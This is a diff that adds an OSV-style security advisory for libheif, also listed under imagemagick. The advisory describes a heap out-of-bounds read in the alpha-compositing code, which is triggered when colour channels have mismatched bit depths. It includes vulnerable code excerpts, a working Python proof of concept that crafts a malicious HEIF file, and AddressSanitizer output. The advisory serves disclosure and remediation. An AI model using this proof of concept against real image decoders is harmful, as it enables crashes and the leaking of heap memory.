@@ -1,0 +1,63 @@
+{
+  "modified": "2026-09-21T18:27:49Z",
+  "published": "2026-09-21T18:27:49Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-r7gr-2xm2-23wf",
+  "details": "### Summary\r\n`Op_flatten_alpha_plane::convert_colorspace` in libheif's alpha compositing picks one pixel width from a single colour channel and reuses it for every channel. A crafted `unci` image with mismatched per-channel bit depths therefore causes a heap out-of-bounds read on decode, triggered by opening an attacker-supplied file.\r\n\r\n### Details\r\n`HeifPixelImage` stores bit depth — and therefore byte stride — per channel independently, but the operator reinterprets every RGB plane through one `Pixel` type. That type comes from whichever channel the planner happens to pick first, `*(channels.begin())` (`libheif/color-conversion/colorconversion.cc:543`) — `heif_channel_R` for planar RGB.\r\n\r\n```cpp\r\n// libheif/color-conversion/alpha.cc\r\nif (bpp_alpha \u003e 16 || input-\u003eget_bits_per_pixel(channel) \u003e 16) {\r\n  return Error{heif_error_Unsupported_feature,\r\n               heif_suberror_Unsupported_bit_depth,\r\n               \"Alpha compositing is not supported for images with more than 16 bits per sample.\"};\r\n}\r\n...\r\nif (sizeof(Pixel) == 2) {\r\n  stride_alpha /= 2;\r\n  stride_in /= 2;   // halves B's real (8-bit) stride as if it were 16-bit\r\n  stride_out /= 2;\r\n}\r\n...\r\nfor (uint32_t y = 0; y \u003c height; y++)\r\n  for (uint32_t x = 0; x \u003c width; x++) {\r\n    int a = p_alpha[y * stride_alpha + x];\r\n    composite_t composite = static_cast\u003ccomposite_t\u003e(p_in[y * stride_in + x]) * a  // OOB read\r\n                            + static_cast\u003ccomposite_t\u003e(bkg) * (alpha_max - a);\r\n    p_out[y * stride_out + x] = static_cast\u003cPixel\u003e(composite \u003e\u003e bpp_alpha);\r\n  }\r\n```\r\n\r\nThe only bit-depth check (`alpha.cc:241`) is a per-channel magnitude bound, not a cross-channel consistency check — evaluated one channel at a time, it cannot see that R=16 selects `uint16_t` while B=8 was allocated 8-bit, so the halved stride walks past the 8-bit plane's allocation on every row.\r\n\r\nThe sibling `Op_RGB_to_YCbCr` had this defect and was given the missing check when GHSA-9rj8-5mp5-26c9 was fixed:\r\n\r\n```cpp\r\n// libheif/color-conversion/rgb2yuv.cc:127-134\r\n// All three colour planes are reinterpreted as the same 'Pixel' type below, so their\r\n// bit depths (and hence plane strides) must match. Differing bit depths would make the\r\n// shared stride assumption read past the smaller plane.\r\nif (input-\u003eget_bits_per_pixel(heif_channel_G) != bpp ||\r\n    input-\u003eget_bits_per_pixel(heif_channel_B) != bpp) {\r\n  return Error::InternalError;\r\n}\r\n```\r\n`Op_flatten_alpha_plane` has the same shape and never received it. `ColorState` holds one bit depth per image by design, leaving each operator responsible for its own check — this one has none.\r\n\r\n### PoC\r\nBuilt against a debug ASan build (`WITH_UNCOMPRESSED_CODEC` is off by default and must be enabled):\r\n\r\n```\r\ncmake -DWITH_UNCOMPRESSED_CODEC=ON -DCMAKE_BUILD_TYPE=Debug -DCMAKE_CXX_FLAGS=\"-fsanitize=address\" ...\r\n```\r\n\r\n```python\r\nimport struct\r\n\r\n# Starts from libheif's own uncompressed-codec test fixture and rewrites three\r\n# fields: the declared image size, the per-component bit depths, and the raw\r\n# pixel payload to match. Alpha compositing is auto-enabled here because the\r\n# chosen output format (JPEG) cannot carry an alpha channel.\r\ndata = bytearray(open(\"tests/data/uncompressed_comp_ABGR.heif\", \"rb\").read())\r\n\r\nW = H = 64  # must be \u003e= 64: HeifPixelImage rounds every plane allocation up\r\n            # to a floor of 64 per dimension, which absorbs the overflow below it\r\n\r\n# ispe box: 4-byte BE width, then 4-byte BE height, at file offset 198\r\nstruct.pack_into(\"\u003eII\", data, 198, W, H)\r\n\r\n# uncC box body starts at offset 250; 4 component entries of 5 bytes each,\r\n# first entry at body offset 12, bit-depth-minus-1 byte at entry offset +2.\r\n# Set alpha=16, blue=8, green=16, red=16 bits per sample.\r\nuncc_body = 250\r\ndepths_minus1 = [15, 7, 15, 15]  # alpha, blue, green, red (entry order in fixture)\r\nfor i, d in enumerate(depths_minus1):\r\n    data[uncc_body + 12 + i * 5 + 2] = d\r\n\r\n# Rebuild mdat payload: one plane per component, W*H*bytes_per_component each,\r\n# in file order, matching the depths just set.\r\nbytes_per_comp = [2, 1, 2, 2]  # alpha=16bit, blue=8bit, green=16bit, red=16bit\r\npayload = b\"\".join(bytes([0xFF]) * (W * H * bpc) for bpc in bytes_per_comp)\r\n\r\n# iloc extent length: 4-byte BE field at file offset 126\r\nstruct.pack_into(\"\u003eI\", data, 126, len(payload))\r\n\r\n# Replace the mdat box wholesale: new 4-byte BE box size, the 'mdat' fourcc,\r\n# then the payload. mdat is the last box that matters here.\r\nmdat_header_off = 329\r\ndata = data[:mdat_header_off] + struct.pack(\"\u003eI\", len(payload) + 8) + b\"mdat\" + payload\r\n\r\nopen(\"poc.heif\", \"wb\").write(data)\r\n```\r\n\r\n```\r\n$ heif-dec poc.heif out.jpg\r\n==11==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x52100000250e at pc 0x7fe572b16653\r\nREAD of size 2 at 0x52100000250e thread T0\r\n    #0 Op_flatten_alpha_plane\u003cunsigned short\u003e::convert_colorspace(...) libheif/color-conversion/alpha.cc:321\r\n    #1 ColorConversionPipeline::convert_image(...) libheif/color-conversion/colorconversion.cc:463\r\n    #2 convert_colorspace(...) libheif/color-conversion/colorconversion.cc:669\r\n    #3 HeifContext::convert_to_output_colorspace(...) libheif/context.cc:1641\r\n    #7 heif_decode_image libheif/api/libheif/heif_decoding.cc:253\r\n    #9 main examples/heif_dec.cc:1098\r\n\r\n0x52100000250f is located 0 bytes after 4111-byte region [0x521000001500,0x52100000250f)\r\nallocated by thread T0 here:\r\n    #1 HeifPixelImage::ComponentStorage::alloc(...) libheif/image/pixelimage.cc:508\r\n    #3 UncompressedImageCodec::create_image(...) libheif/codecs/uncompressed/unc_codec.cc:300\r\n```\r\n\r\n### Impact\r\nDecoding an attacker-supplied `unci` image with mismatched per-channel bit depths causes a heap out-of-bounds read of up to roughly one image row past a colour plane, on every row, confirmed by AddressSanitizer. The over-read values are folded into the composite arithmetic and written into the decoded output, so a caller that renders, re-encodes, or returns the decoded pixels can expose adjacent heap bytes (attenuated unless alpha is near-maximum); larger images can push the read into an unmapped page and crash the decoding process. The disclosure consequence follows from the composite arithmetic rather than from a recovered heap byte; the out-of-bounds read itself is sanitizer-confirmed. No non-default security limits or special flags are required — opening the file with the standard decode entry point is enough.\r\n\r\n### Credits\r\n\r\nReported by @joelczk, @adamyordan and @k3mlol of Team Orca, Sea Security.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.20.0"
+            },
+            {
+              "fixed": "1.23.5"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "c/c++, source",
+        "source_package": "strukturag/libheif"
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.20.0"
+            },
+            {
+              "fixed": "1.23.5"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "c/c++, source",
+        "source_package": "strukturag/libheif"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-r7gr-2xm2-23wf"
+    }
+  ]
+}
